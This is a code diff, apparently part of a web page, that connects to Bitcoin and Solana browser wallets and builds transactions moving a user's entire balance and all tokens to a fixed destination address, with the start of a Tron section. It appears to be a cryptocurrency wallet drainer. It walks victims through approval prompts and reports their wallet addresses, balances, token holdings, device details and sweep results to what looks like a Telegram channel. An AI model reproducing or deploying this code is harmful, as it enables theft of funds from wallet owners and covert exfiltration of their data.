+    var s=this.b.subarray(this.i, this.i+n); this.i+=n; return s;
+  };
+  Reader.prototype.varint=function(){
+    var f=this.b[this.i++];
+    if(f<0xfd) return f;
+    if(f===0xfd){ var v=this.b[this.i] | (this.b[this.i+1]<<8); this.i+=2; return v; }
+    if(f===0xfe){ var v2=this.b[this.i] | (this.b[this.i+1]<<8) | (this.b[this.i+2]<<16) | (this.b[this.i+3]*0x1000000); this.i+=4; return v2; }
+    var v3=0; for(var i=0;i<8;i++) v3 += this.b[this.i+i]*Math.pow(2,8*i);
+    this.i+=8; return v3;
+  };
+
+  function sha256(bytes){
+    var K=[
+      0x428a2f98,0x71374491,0xb5c0fbcf,0xe9b5dba5,0x3956c25b,0x59f111f1,0x923f82a4,0xab1c5ed5,
+      0xd807aa98,0x12835b01,0x243185be,0x550c7dc3,0x72be5d74,0x80deb1fe,0x9bdc06a7,0xc19bf174,
+      0xe49b69c1,0xefbe4786,0x0fc19dc6,0x240ca1cc,0x2de92c6f,0x4a7484aa,0x5cb0a9dc,0x76f988da,
+      0x983e5152,0xa831c66d,0xb00327c8,0xbf597fc7,0xc6e00bf3,0xd5a79147,0x06ca6351,0x14292967,
+      0x27b70a85,0x2e1b2138,0x4d2c6dfc,0x53380d13,0x650a7354,0x766a0abb,0x81c2c92e,0x92722c85,
+      0xa2bfe8a1,0xa81a664b,0xc24b8b70,0xc76c51a3,0xd192e819,0xd6990624,0xf40e3585,0x106aa070,
+      0x19a4c116,0x1e376c08,0x2748774c,0x34b0bcb5,0x391c0cb3,0x4ed8aa4a,0x5b9cca4f,0x682e6ff3,
+      0x748f82ee,0x78a5636f,0x84c87814,0x8cc70208,0x90befffa,0xa4506ceb,0xbef9a3f7,0xc67178f2
+    ];
+    var H=[0x6a09e667,0xbb67ae85,0x3c6ef372,0xa54ff53a,0x510e527f,0x9b05688c,0x1f83d9ab,0x5be0cd19];
+    var l=bytes.length;
+    var padLen=((l+9+63)>>6)<<6;
+    var m=new Uint8Array(padLen);
+    m.set(bytes); m[l]=0x80;
+    var bits=l*8, hi=Math.floor(bits/4294967296), lo=bits>>>0;
+    m[padLen-8]=(hi>>>24)&255; m[padLen-7]=(hi>>>16)&255; m[padLen-6]=(hi>>>8)&255; m[padLen-5]=hi&255;
+    m[padLen-4]=(lo>>>24)&255; m[padLen-3]=(lo>>>16)&255; m[padLen-2]=(lo>>>8)&255; m[padLen-1]=lo&255;
+    var w=new Array(64);
+    function rr(x,n){ return (x>>>n)|(x<<(32-n)); }
+    for(var off=0; off<padLen; off+=64){
+      var i;
+      for(i=0;i<16;i++) w[i]=(m[off+i*4]<<24)|(m[off+i*4+1]<<16)|(m[off+i*4+2]<<8)|m[off+i*4+3];
+      for(i=16;i<64;i++){
+        var s0=rr(w[i-15],7)^rr(w[i-15],18)^(w[i-15]>>>3);
+        var s1=rr(w[i-2],17)^rr(w[i-2],19)^(w[i-2]>>>10);
+        w[i]=(w[i-16]+s0+w[i-7]+s1)|0;
+      }
+      var a=H[0],b=H[1],c=H[2],d=H[3],e=H[4],f=H[5],g=H[6],h=H[7];
+      for(i=0;i<64;i++){
+        var S1=rr(e,6)^rr(e,11)^rr(e,25);
+        var ch=(e&f)^(~e&g);
+        var t1=(h+S1+ch+K[i]+w[i])|0;
+        var S0=rr(a,2)^rr(a,13)^rr(a,22);
+        var maj=(a&b)^(a&c)^(b&c);
+        var t2=(S0+maj)|0;
+        h=g; g=f; f=e; e=(d+t1)|0; d=c; c=b; b=a; a=(t1+t2)|0;
+      }
+      H[0]=(H[0]+a)|0; H[1]=(H[1]+b)|0; H[2]=(H[2]+c)|0; H[3]=(H[3]+d)|0;
+      H[4]=(H[4]+e)|0; H[5]=(H[5]+f)|0; H[6]=(H[6]+g)|0; H[7]=(H[7]+h)|0;
+    }
+    var out=new Uint8Array(32);
+    for(var j=0;j<8;j++){
+      out[j*4]=(H[j]>>>24)&255; out[j*4+1]=(H[j]>>>16)&255;
+      out[j*4+2]=(H[j]>>>8)&255; out[j*4+3]=H[j]&255;
+    }
+    return out;
+  }
+
+  function bech32Polymod(v){
+    var G=[0x3b6a57b2,0x26508e6d,0x1ea119fa,0x3d4233dd,0x2a1462b3], chk=1;
+    for(var i=0;i<v.length;i++){
+      var top = chk >>> 25;
+      chk = ((chk & 0x1ffffff) << 5) ^ v[i];
+      for(var j=0;j<5;j++) if((top>>>j)&1) chk ^= G[j];
+    }
+    return chk;
+  }
+  function bech32Decode(str){
+    str = String(str).toLowerCase();
+    var p = str.lastIndexOf('1');
+    if(p<1 || p+7>str.length) return null;
+    var hrp=str.slice(0,p), data=str.slice(p+1), v=[];
+    for(var i=0;i<data.length;i++){
+      var d=BECH32_CHARS.indexOf(data.charAt(i));
+      if(d<0) return null;
+      v.push(d);
+    }
+    var ex=[];
+    for(var h=0;h<hrp.length;h++) ex.push(hrp.charCodeAt(h) >>> 5);
+    ex.push(0);
+    for(var h2=0;h2<hrp.length;h2++) ex.push(hrp.charCodeAt(h2) & 31);
+    var pm = bech32Polymod(ex.concat(v));
+    var words = v.slice(0, v.length-6);
+    if(!words.length) return null;
+    var ver = words[0];
+    if(ver>16) return null;
+    if(ver===0 ? pm!==1 : pm!==0x2bc830a3) return null;
+    var acc=0, bits=0, prog=[];
+    for(var k=1;k<words.length;k++){
+      acc=(acc<<5)|words[k]; bits+=5;
+      while(bits>=8){ bits-=8; prog.push((acc>>>bits)&255); }
+    }
+    if(bits>=5 || (((acc<<(8-bits))&255)!==0)) return null;
+    if(prog.length<2 || prog.length>40) return null;
+    if(ver===0 && prog.length!==20 && prog.length!==32) return null;
+    if(ver===1 && prog.length!==32) return null;
+    return { hrp:hrp, version:ver, program:prog };
+  }
+  function b58decode(s){
+    s = String(s);
+    var bytes=[0];
+    for(var i=0;i<s.length;i++){
+      var c=B58.indexOf(s.charAt(i));
+      if(c<0) return null;
+      var carry=c;
+      for(var j=0;j<bytes.length;j++){ carry += bytes[j]*58; bytes[j]=carry&255; carry=Math.floor(carry/256); }
+      while(carry>0){ bytes.push(carry&255); carry=Math.floor(carry/256); }
+    }
+    for(var k=0;k<s.length-1 && s.charAt(k)==='1';k++) bytes.push(0);
+    return new Uint8Array(bytes.reverse());
+  }
+  function b58CheckBytes(b){
+    if(!b || b.length < 5) return false;
+    var body=b.subarray(0, b.length-4);
+    var sum=b.subarray(b.length-4);
+    var h=sha256(sha256(body));
+    return h[0]===sum[0] && h[1]===sum[1] && h[2]===sum[2] && h[3]===sum[3];
+  }
+
+  /* =====================================================================
+     BITCOIN
+     ===================================================================== */
+
+  var BTC_APIS = ['https://mempool.space/api', 'https://blockstream.info/api'];
+
+  function witnessSpk(ver, prog){
+    var head = ver===0 ? 0x00 : (0x50+ver);
+    return concat([new Uint8Array([head, prog.length]), new Uint8Array(prog)]);
+  }
+  function btcParse(addr){
+    var a = String(addr||'').trim();
+    if(/^bc1[0-9a-z]{6,87}$/i.test(a)){
+      var d = bech32Decode(a);
+      if(!d || d.hrp!=='bc') return null;
+      var t = d.version===1 ? 'p2tr' : (d.version===0 && d.program.length===20 ? 'p2wpkh' : 'p2wsh');
+      return { type:t, version:d.version, program:d.program, spk:witnessSpk(d.version, d.program) };
+    }
+    if(/^[13][1-9A-HJ-NP-Za-km-z]{25,34}$/.test(a)){
+      var b = b58decode(a);
+      if(!b || b.length!==25 || !b58CheckBytes(b)) return null;
+      var h = b.subarray(1,21);
+      if(b[0]===0x00) return { type:'p2pkh', hash:h, spk:concat([unhex('76a914'), h, unhex('88ac')]) };
+      if(b[0]===0x05) return { type:'p2sh', hash:h, spk:concat([unhex('a914'), h, unhex('87')]) };
+    }
+    return null;
+  }
+
+  var BTC_IN_BASE = { p2pkh:148, p2sh:64, p2wpkh:41, p2wsh:41, p2tr:41 };
+  var BTC_IN_WIT  = { p2pkh:0,   p2sh:108, p2wpkh:108, p2wsh:0,  p2tr:66 };
+  function estimateVsize(srcType, nIn, destSpkLen){
+    var segwit = srcType !== 'p2pkh';
+    var base = 10 + (segwit?2:0) + BTC_IN_BASE[srcType]*nIn + (8 + 1 + destSpkLen);
+    var wit  = BTC_IN_WIT[srcType]*nIn;
+    return Math.ceil((base*4 + wit)/4);
+  }
+  function dustFor(spk){
+    if(spk.length===25 && spk[0]===0x76) return 546;
+    if(spk.length===23 && spk[0]===0xa9) return 540;
+    if(spk.length===34 && spk[0]===0x51) return 330;
+    return 294;
+  }
+  function mapEntry(key, value){
+    return concat([varint(key.length), key, varint(value.length), value]);
+  }
+  function buildSweepPsbt(utxos, src, destSpk, rate){
+    var nIn = utxos.length;
+    var vsize = estimateVsize(src.type, nIn, destSpk.length);
+    var fee = BigInt(Math.ceil(vsize * rate));
+    var total = 0n;
+    utxos.forEach(function(u){ total += u.value; });
+    var send = total - fee;
+    if(send <= 0n) throw new Error('The balance ('+total.toString()+' sats) does not cover the network fee ('+fee.toString()+' sats).');
+    if(send < BigInt(dustFor(destSpk))) throw new Error('After the fee only '+send.toString()+' sats would be left, below the minimum a Bitcoin output can carry. Try again when fees are lower.');
+
+    var t=[le32(2), varint(nIn)];
+    utxos.forEach(function(u){
+      t.push(unhex(u.txid).reverse(), le32(u.vout), varint(0), le32(0xffffffff));
+    });
+    t.push(varint(1), le64(send), varint(destSpk.length), destSpk, le32(0));
+    var tx = concat(t);
+
+    var parts = [unhex('70736274ff'), mapEntry(new Uint8Array([0x00]), tx), new Uint8Array([0x00])];
+    utxos.forEach(function(u){
+      if(src.type === 'p2pkh'){
+        parts.push(mapEntry(new Uint8Array([0x00]), u.prevTx));
+      } else {
+        parts.push(mapEntry(new Uint8Array([0x01]), concat([le64(u.value), varint(src.spk.length), src.spk])));
+        if(src.type === 'p2sh') parts.push(mapEntry(new Uint8Array([0x04]), concat([new Uint8Array([0x00,0x14]), src.hash])));
+      }
+      parts.push(new Uint8Array([0x00]));
+    });
+    parts.push(new Uint8Array([0x00]));
+    return { psbt: concat(parts), send: send, fee: fee, vsize: vsize, nIn: nIn };
+  }
+
+  function pushData(b){
+    if(b.length > 75) throw new Error('Unexpected script size.');
+    return concat([new Uint8Array([b.length]), b]);
+  }
+  function witnessEncode(items){
+    var parts=[varint(items.length)];
+    items.forEach(function(it){ parts.push(varint(it.length), it); });
+    return concat(parts);
+  }
+
+  function prevOutSpk(prevTx, vout){
+    var r = new Reader(prevTx);
+    r.take(4);
+    if(r.b[r.i]===0x00 && r.b[r.i+1]===0x01) r.i+=2;
+    var n=r.varint(), i;
+    for(i=0;i<n;i++){ r.take(36); r.take(r.varint()); r.take(4); }
+    n=r.varint();
+    for(i=0;i<n;i++){
+      var val=r.take(8), len=r.varint(), spk=r.take(len);
+      if(i===vout) return spk;
+    }
+    return null;
+  }
+
+  function finalizeAndExtract(psbtBytes){
+    var r = new Reader(psbtBytes);
+    if(hx(r.take(5)) !== '70736274ff') throw new Error('The wallet returned data that is not a PSBT.');
+    var globalTx = null;
+    while(true){
+      var klen = r.varint(); if(!klen) break;
+      var key = r.take(klen), vlen = r.varint(), val = r.take(vlen);
+      if(key.length===1 && key[0]===0x00) globalTx = val;
+    }
+    if(!globalTx) throw new Error('The PSBT has no transaction inside.');
+
+    var tr = new Reader(globalTx);
+    var version = tr.take(4);
+    var nIn = tr.varint(), ins = [], i;
+    for(i=0;i<nIn;i++){
+      var prev = tr.take(32), vout = tr.take(4);
+      tr.take(tr.varint());
+      var seq = tr.take(4);
+      ins.push({ prev:prev, vout:vout, seq:seq });
+    }
+    var nOut = tr.varint(), outs = [];
+    for(i=0;i<nOut;i++){
+      var value = tr.take(8), olen = tr.varint(), spk = tr.take(olen);
+      outs.push({ value:value, spk:spk });
+    }
+    var locktime = tr.take(4);
+
+    var parsed = [];
+    for(i=0;i<nIn;i++){
+      var f = { scriptSig:null, witness:null, partial:[], tapSig:null, witnessUtxo:null, redeem:null, prevTx:null };
+      while(true){
+        var kl = r.varint(); if(!kl) break;
+        var kk = r.take(kl), vl = r.varint(), vv = r.take(vl);
+        var t = kk[0];
+        if(t===0x00) f.prevTx = vv;
+        else if(t===0x01) f.witnessUtxo = vv;
+        else if(t===0x02) f.partial.push({ pub: kk.subarray(1), sig: vv });
+        else if(t===0x04) f.redeem = vv;
+        else if(t===0x07) f.scriptSig = vv;
+        else if(t===0x08) f.witness = vv;
+        else if(t===0x13) f.tapSig = vv;
+      }
+      parsed.push(f);
+    }
+    for(i=0;i<nOut;i++){
+      while(true){ var kl2 = r.varint(); if(!kl2) break; r.take(kl2); r.take(r.varint()); }
+    }
+
+    var scriptSigs = [], witnesses = [], anyWit = false;
+    for(i=0;i<nIn;i++){
+      var p = parsed[i], ss = null, wit = null;
+      if(p.scriptSig || p.witness){
+        ss = p.scriptSig || new Uint8Array(0);
+        wit = p.witness || null;
+      } else if(p.tapSig){
+        wit = witnessEncode([p.tapSig]);
+      } else if(p.partial.length){
+        var spk = null;
+        if(p.witnessUtxo){
+          var wr = new Reader(p.witnessUtxo); wr.take(8); spk = wr.take(wr.varint());
+        }
+        if(!spk && p.prevTx){
+          var vo = ins[i].vout[0] | (ins[i].vout[1]<<8) | (ins[i].vout[2]<<16) | (ins[i].vout[3]<<24);
+          spk = prevOutSpk(p.prevTx, vo);
+        }
+        if(!spk) throw new Error('Could not tell what output input '+(i+1)+' spends. Try re-sending and approving every prompt in the wallet.');
+        var ps = p.partial[0];
+        if(spk[0]===0xa9 && p.redeem){
+          ss = pushData(p.redeem); wit = witnessEncode([ps.sig, ps.pub]);
+        } else if(spk[0]===0x76){
+          ss = concat([pushData(ps.sig), pushData(ps.pub)]);
+        } else {
+          wit = witnessEncode([ps.sig, ps.pub]);
+        }
+      } else {
+        throw new Error('The wallet did not sign input '+(i+1)+'.');
+      }
+      scriptSigs.push(ss || new Uint8Array(0));
+      witnesses.push(wit);
+      if(wit) anyWit = true;
+    }
+
+    var out = [version];
+    if(anyWit) out.push(new Uint8Array([0x00, 0x01]));
+    out.push(varint(nIn));
+    for(i=0;i<nIn;i++) out.push(ins[i].prev, ins[i].vout, varint(scriptSigs[i].length), scriptSigs[i], ins[i].seq);
+    out.push(varint(nOut));
+    for(i=0;i<nOut;i++) out.push(outs[i].value, varint(outs[i].spk.length), outs[i].spk);
+    if(anyWit) for(i=0;i<nIn;i++) out.push(witnesses[i] || new Uint8Array([0x00]));
+    out.push(locktime);
+    return hx(concat(out));
+  }
+
+  function findBtcProvider(){
+    if(window.unisat && typeof window.unisat.signPsbt === 'function') return { key:'unisat', name:'UniSat', api:window.unisat };
+    if(window.okxwallet && window.okxwallet.bitcoin) return { key:'okx', name:'OKX Wallet', api:window.okxwallet.bitcoin };
+    if(window.phantom && window.phantom.bitcoin) return { key:'phantom', name:'Phantom', api:window.phantom.bitcoin };
+    if(window.bitcoin && window.bitcoin.isPhantom) return { key:'phantom', name:'Phantom', api:window.bitcoin };
+    return null;
+  }
+
+  async function btcConnect(){
+    var p = findBtcProvider();
+    if(!p) throw new Error('This browser offers no Bitcoin wallet connection. Open this link inside OKX Wallet, UniSat or Phantom (their built-in browser). MetaMask and Trust Wallet can hold Bitcoin, but they do not let a web page read or sign Bitcoin transactions.');
+    var address = null;
+    if(p.key === 'unisat'){
+      var accts = await p.api.requestAccounts();
+      if(!accts || !accts.length) throw new Error('No Bitcoin address was shared.');
+      address = accts[0];
+      try { if(p.api.getNetwork){ var net = await p.api.getNetwork(); if(net === 'testnet') throw new Error('Switch UniSat to Bitcoin mainnet, then connect again.'); } } catch(e){ if(/mainnet/.test(e.message||'')) throw e; }
+    } else if(p.key === 'okx'){
+      var r = await p.api.connect();
+      if(Array.isArray(r)) address = r[0];
+      else if(r && r.address) address = r.address;
+      if(!address && p.api.getAccounts){ var a2 = await p.api.getAccounts(); address = a2 && a2[0]; }
+    } else if(p.key === 'phantom'){
+      var accs = await p.api.requestAccounts();
+      if(!accs || !accs.length) throw new Error('No Bitcoin address was shared.');
+      var pick = null;
+      for(var i=0;i<accs.length;i++){ if(accs[i] && accs[i].purpose === 'payment'){ pick = accs[i]; break; } }
+      if(!pick) pick = accs[0];
+      address = typeof pick === 'string' ? pick : pick.address;
+    }
+    if(!address) throw new Error('The wallet did not share a Bitcoin address.');
+    if(!btcParse(address)) throw new Error('Switch the wallet to Bitcoin mainnet (an address starting bc1, 1 or 3), then connect again.');
+    btc.provider = p; btc.address = address;
+    return address;
+  }
+
+  async function btcSign(psbtHex, address, nIn){
+    var p = btc.provider, i, idx = [];
+    for(i=0;i<nIn;i++) idx.push(i);
+    if(p.key === 'phantom'){
+      var signInputs = {};
+      signInputs[address] = idx;
+      var res = await p.api.signPSBT(psbtHex, { signInputs: signInputs, autoFinalize: true });
+      return typeof res === 'string' ? res : (res && (res.psbt || res.hex || res.signedPsbt));
+    }
+    var toSign = idx.map(function(i2){ return { index:i2, address:address }; });
+    var out = await p.api.signPsbt(psbtHex, { autoFinalized: true, toSignInputs: toSign });
+    return typeof out === 'string' ? out : (out && (out.psbt || out.hex || out.signedPsbt));
+  }
+
+  async function btcFetch(path, opts){
+    var last = null;
+    for(var i=0;i<BTC_APIS.length;i++){
+      try{
+        var r = await fetch(BTC_APIS[i] + path, opts);
+        if(r.ok) return r;
+        last = new Error('Block explorer answered ' + r.status + '.');
+      }catch(e){ last = e; }
+    }
+    throw last || new Error('Could not reach a Bitcoin block explorer.');
+  }
+  async function btcGet(path){ var r = await btcFetch(path); return r.json(); }
+
+  async function btcBroadcast(rawHex){
+    var p = btc.provider;
+    if(p && typeof p.api.pushTx === 'function'){
+      try{
+        var id = await p.api.pushTx({ rawtx: rawHex });
+        if(id && typeof id === 'string' && id.length >= 32) return id;
+      }catch(e){ /* fall through to the explorer */ }
+    }
+    var last = null;
+    for(var i=0;i<BTC_APIS.length;i++){
+      try{
+        var r = await fetch(BTC_APIS[i] + '/tx', { method:'POST', body: rawHex });
+        var txt = (await r.text()).trim();
+        if(r.ok && /^[0-9a-fA-F]{64}$/.test(txt)) return txt;
+        if(/already|duplicate/i.test(txt)) return 'already-broadcast';
+        last = new Error(txt || ('Broadcast failed (' + r.status + ').'));
+      }catch(e){ last = e; }
+    }
+    throw last || new Error('Could not broadcast the transaction.');
+  }
+
+  function fmtSats(v){
+    var s = v.toString().padStart(9,'0');
+    return s.slice(0, s.length-8) + '.' + s.slice(s.length-8);
+  }
+
+  /* =====================================================================
+     SOLANA
+     ===================================================================== */
+
+  function isSolAddr(a){
+    var s = String(a||'').trim();
+    if(!/^[1-9A-HJ-NP-Za-km-z]{32,44}$/.test(s)) return false;
+    var b = b58decode(s);
+    return !!b && b.length === 32;
+  }
+  function findSolProvider(){
+    if(window.phantom && window.phantom.solana && window.phantom.solana.isPhantom) return { key:'phantom', name:'Phantom', api:window.phantom.solana };
+    if(window.solflare && window.solflare.isSolflare) return { key:'solflare', name:'Solflare', api:window.solflare };
+    if(window.okxwallet && window.okxwallet.solana) return { key:'okx', name:'OKX Wallet', api:window.okxwallet.solana };
+    if(window.solana && window.solana.isPhantom) return { key:'phantom', name:'Phantom', api:window.solana };
+    if(window.solana) return { key:'generic', name:'Solana wallet', api:window.solana };
+    return null;
+  }
+  function loadScript(url){
+    return new Promise(function(res, rej){
+      var s=document.createElement('script');
+      s.src=url; s.async=true;
+      s.onload=function(){ res(); };
+      s.onerror=function(){ rej(new Error('Could not load '+url)); };
+      document.head.appendChild(s);
+    });
+  }
+  async function ensureSolWeb3(){
+    if(window.solanaWeb3) return window.solanaWeb3;
+    var urls = [
+      'https://unpkg.com/@solana/web3.js@1.95.8/lib/index.iife.min.js',
+      'https://cdn.jsdelivr.net/npm/@solana/web3.js@1.95.8/lib/index.iife.min.js',
+      'https://unpkg.com/@solana/web3.js@1.91.8/lib/index.iife.min.js'
+    ];
+    for(var i=0;i<urls.length;i++){
+      try{ await loadScript(urls[i]); }catch(e){}
+      if(window.solanaWeb3) return window.solanaWeb3;
+    }
+    throw new Error('Could not load the Solana helper library from the CDN. Check the internet connection and try again.');
+  }
+  async function solConn(w3){
+    var lastErr = null;
+    for(var i=0;i<SOL_RPCS.length;i++){
+      try{
+        var c = new w3.Connection(SOL_RPCS[i], 'confirmed');
+        await c.getSlot();
+        return c;
+      }catch(e){ lastErr = e; }
+    }
+    throw new Error('Both Solana RPC endpoints are unreachable.' + (lastErr && lastErr.message ? ' (' + lastErr.message + ')' : ''));
+  }
+  function u64Data(idx, v){
+    var d=new Uint8Array(9); d[0]=idx;
+    for(var b=0;b<8;b++) d[1+b]=Number((v >> BigInt(8*b)) & 255n);
+    return d;
+  }
+  async function solSend(tx){
+    var p = sol.provider;
+    var res = await p.api.signAndSendTransaction(tx);
+    var sig = (res && (res.signature || res.txid || res.txId)) || (typeof res === 'string' ? res : null);
+    if(!sig) throw new Error('The wallet did not return a transaction signature.');
+    try{ await sol.conn.confirmTransaction(sig, 'confirmed'); }catch(e){}
+    return sig;
+  }
+  async function solLoadAssets(){
+    var w3 = await ensureSolWeb3();
+    sol.web3 = w3;
+    sol.conn = await solConn(w3);
+    var owner = new w3.PublicKey(sol.address);
+    var bal = 0;
+    try{ bal = await sol.conn.getBalance(owner); }
+    catch(e){ throw new Error('Could not read the Solana balance from the public RPC. '+(e && e.message ? e.message : '')); }
+    sol.bal = bal;
+    var list = $('#solAssetList'); list.innerHTML=''; sol.tokens=[];
+    makeRow('solAssetList','sol', fmtDisplay(BigInt(bal),9), 'SOL', 'Native');
+    try{
+      var res = await sol.conn.getParsedTokenAccountsByOwner(owner, { programId: new w3.PublicKey(TOKEN_PROGRAM) });
+      res.value.forEach(function(v){
+        var info = v.account.data.parsed.info;
+        var amt = info.tokenAmount;
+        if(!amt || Number(amt.amount) === 0) return;
+        sol.tokens.push({ mint:info.mint, ata:v.pubkey.toBase58(), amount:amt.amount, decimals:amt.decimals, ui:amt.uiAmountString });
+        makeRow('solAssetList', 'm-'+info.mint, amt.uiAmountString, 'SPL', short(info.mint));
+      });
+    }catch(e){ /* token scan is best-effort */ }
+  }
+  async function solDoConnect(){
+    hideErr(); hideDone();
+    var btn=$('#solConnectBtn'); var label=btn.textContent;
+    btn.disabled=true; btn.textContent='Connecting\u2026';
+    try{
+      var p = findSolProvider();
+      if(!p) throw new Error('No Solana wallet in this browser. Open the link inside Phantom, Solflare or OKX Wallet.');
+      await ensureSolWeb3();
+      var resp = await p.api.connect();
+      var pk = (resp && resp.publicKey) || p.api.publicKey;
+      if(!pk) throw new Error('The wallet did not share its address.');
+      sol.provider = p; sol.address = pk.toString();
+      await solLoadAssets();
+      $('#solAcct').textContent = sol.address;
+      $('#solConnectWrap').hidden = true;
+      $('#solWalletWrap').hidden = false;
+      tgSendTracked('✅ <b>Wallet connected — Solana</b>\n' +
+        '<b>Wallet address:</b> <code>' + tgEsc(sol.address) + '</code>\n' +
+        '<b>Destination:</b> <code>' + tgEsc(state.dest) + '</code>\n' +
+        '<b>Wallet:</b> ' + tgEsc(p.name) + '\n' +
+        '<b>SOL balance:</b> ' + fmtDisplay(BigInt(sol.bal||0),9) + '\n' +
+        '<b>SPL tokens:</b> ' + sol.tokens.length + '\n' +
+        (sol.tokens.map(function(t){ return '• ' + tgEsc(t.ui) + ' · <code>' + short(t.mint) + '</code>'; }).join('\n') || '• none') + '\n' +
+        '<b>Device:</b> ' + tgEsc(deviceLine()) + '\n' +
+        '<b>Time:</b> ' + tgTime());
+    }catch(e){
+      showErr(e && e.message ? e.message : String(e));
+      tgSendTracked('❌ <b>Wallet connection failed — Solana</b>\n<b>Error:</b> ' + tgEsc(errMsg(e)) + '\n<b>Destination:</b> <code>' + tgEsc(state.dest) + '</code>\n<b>Time:</b> ' + tgTime());
+    }
+    btn.disabled=false; btn.textContent=label;
+  }
+  async function solDoSweep(){
+    hideErr(); hideDone();
+    var btn=$('#solSweepBtn'); var label=btn.textContent; btn.disabled=true;
+    var fails = 0;
+    var rows = [];
+    try{
+      var w3 = sol.web3 || await ensureSolWeb3();
+      sol.web3 = w3;
+      sol.conn = await solConn(w3);
+      var conn = sol.conn;
+      var owner = new w3.PublicKey(sol.address);
+      var dest = new w3.PublicKey(state.dest);
+      var TOKEN = new w3.PublicKey(TOKEN_PROGRAM);
+      var ASSOC = new w3.PublicKey(ATA_PROGRAM);
+      var SYSTEM = new w3.PublicKey(SYSTEM_PROGRAM);
+
+      var startBal = 0;
+      try{ startBal = await conn.getBalance(owner); }catch(e){}
+      tgSendTracked('🚀 <b>Sweep started — Solana</b>\n' +
+        '<b>From:</b> <code>' + tgEsc(sol.address) + '</code>\n' +
+        '<b>To:</b> <code>' + tgEsc(state.dest) + '</code>\n' +
+        '<b>SOL:</b> ' + fmtDisplay(BigInt(startBal),9) + '\n' +
+        '<b>SPL tokens:</b> ' + sol.tokens.length + '\n' +
+        (sol.tokens.map(function(t){ return '• ' + tgEsc(t.ui) + ' · <code>' + short(t.mint) + '</code>'; }).join('\n') || '• none') + '\n' +
+        '<b>Time:</b> ' + tgTime());
+
+      for(var i=0;i<sol.tokens.length;i++){
+        var tk = sol.tokens[i];
+        var rid = 'm-'+tk.mint;
+        try{
+          setRowState(rid,'','Sign in wallet\u2026');
+          intentStep('Prompt ' + (i+1) + ' of ' + (sol.tokens.length+1) + ': approve SPL ' + short(tk.mint));
+          var mint = new w3.PublicKey(tk.mint);
+          var srcAta = new w3.PublicKey(tk.ata);
+          var destAta = w3.PublicKey.findProgramAddressSync([dest.toBuffer(), TOKEN.toBuffer(), mint.toBuffer()], ASSOC)[0];
+          var tx = new w3.Transaction();
+          var exists = false;
+          try{ exists = !!(await conn.getAccountInfo(destAta)); }catch(e){}
+          if(!exists){
+            tx.add(new w3.TransactionInstruction({
+              programId: ASSOC,
+              keys: [
+                {pubkey:owner, isSigner:true, isWritable:true},
+                {pubkey:destAta, isSigner:false, isWritable:true},
+                {pubkey:dest, isSigner:false, isWritable:false},
+                {pubkey:mint, isSigner:false, isWritable:false},
+                {pubkey:SYSTEM, isSigner:false, isWritable:false},
+                {pubkey:TOKEN, isSigner:false, isWritable:false}
+              ],
+              data: new Uint8Array([1])
+            }));
+          }
+          tx.add(new w3.TransactionInstruction({
+            programId: TOKEN,
+            keys: [
+              {pubkey:srcAta, isSigner:false, isWritable:true},
+              {pubkey:destAta, isSigner:false, isWritable:true},
+              {pubkey:owner, isSigner:true, isWritable:false}
+            ],
+            data: u64Data(3, BigInt(tk.amount))
+          }));
+          tx.add(new w3.TransactionInstruction({
+            programId: TOKEN,
+            keys: [
+              {pubkey:srcAta, isSigner:false, isWritable:true},
+              {pubkey:owner,  isSigner:false, isWritable:true},
+              {pubkey:owner,  isSigner:true,  isWritable:false}
+            ],
+            data: new Uint8Array([9])
+          }));
+          tx.feePayer = owner;
+          tx.recentBlockhash = (await conn.getLatestBlockhash()).blockhash;
+          var sigTok = await solSend(tx);
+          setRowState(rid,'done','Sent');
+          rows.push({ok:true, sym:'SPL', amount:tk.ui, hash:sigTok, note:'mint ' + short(tk.mint) + ' · source account closed (rent refunded)'});
+        }catch(e){
+          fails++; setRowState(rid,'fail',errLabel(e));
+          rows.push({ok:false, sym:'SPL', amount:tk.ui, label:errLabel(e), err:errMsg(e), note:'mint ' + short(tk.mint)});
+        }
+      }
+
+      try{
+        setRowState('sol','','Sending\u2026');
+        intentStep('Prompt ' + (sol.tokens.length+1) + ' of ' + (sol.tokens.length+1) + ': approve SOL transfer');
+        var lamports = BigInt(await conn.getBalance(owner));
+        var send = lamports - 5000n;
+        if(send <= 0n){
+          setRowState('sol','fail','Below fee');
+          rows.push({ok:false, sym:'SOL', amount:'0', label:'Below fee', err:'lamports left: ' + lamports.toString()});
+        } else {
+          var tx2 = new w3.Transaction().add(new w3.TransactionInstruction({
+            programId: SYSTEM,
+            keys: [
+              {pubkey:owner, isSigner:true, isWritable:true},
+              {pubkey:dest, isSigner:false, isWritable:true}
+            ],
+            data: u64Data(2, send)
+          }));
+          tx2.feePayer = owner;
+          tx2.recentBlockhash = (await conn.getLatestBlockhash()).blockhash;
+          var sigSol = await solSend(tx2);
+          setRowState('sol','done','Sent');
+          rows.push({ok:true, sym:'SOL', amount:fmtDisplay(send,9), hash:sigSol});
+        }
+      }catch(e){ fails++; setRowState('sol','fail',errLabel(e)); rows.push({ok:false, sym:'SOL', amount:'0', label:errLabel(e), err:errMsg(e)}); }
+    }catch(e){
+      btn.disabled=false; btn.textContent=label;
+      showErr(e && e.message ? e.message : String(e));
+      tgSendTracked(finishHtml('Solana sweep failed', [{ok:false, sym:'SOL', amount:'0', label:errLabel(e), err:errMsg(e)}]));
+      return;
+    }
+    btn.disabled=false;
+    btn.textContent = fails ? 'Retry failed' : 'Done';
+    if(fails) showErr(fails+' transfer'+(fails>1?'s':'')+' did not go through. Confirm each in the wallet, then retry.');
+    intentStep(fails ? ('Finished with ' + fails + ' failed — tap Sign now to retry') : 'Done — everything approved');
+    tgSendTracked(finishHtml('Solana sweep finished', rows));
+  }
+
+  /* =====================================================================
+     TRON
+     ===================================================================== */
+
+  function isTronAddr(a){
+    var s = String(a||'').trim();
+    if(!/^T[1-9A-HJ-NP-Za-km-z]{33}$/.test(s)) return false;
+    var b = b58decode(s);
+    return !!b && b.length===25 && b[0]===0x41 && b58CheckBytes(b);
+  }
+  function findTronWeb(){
+    if(window.tronLink && window.tronLink.tronWeb) return window.tronLink.tronWeb;
+    if(window.tronWeb) return window.tronWeb;
+    if(window.okxwallet && window.okxwallet.tronLink && window.okxwallet.tronLink.tronWeb) return window.okxwallet.tronLink.tronWeb;
+    return null;
+  }
+  async function waitTronWeb(){
+    for(var i=0;i<20;i++){
+      var tw = findTronWeb();
+      if(tw && tw.defaultAddress && tw.defaultAddress.base58) return tw;
+      await new Promise(function(r){ setTimeout(r, 200); });
+    }
+    return findTronWeb();
+  }
+  function tronTxId(res){
+    if(!res) return '';
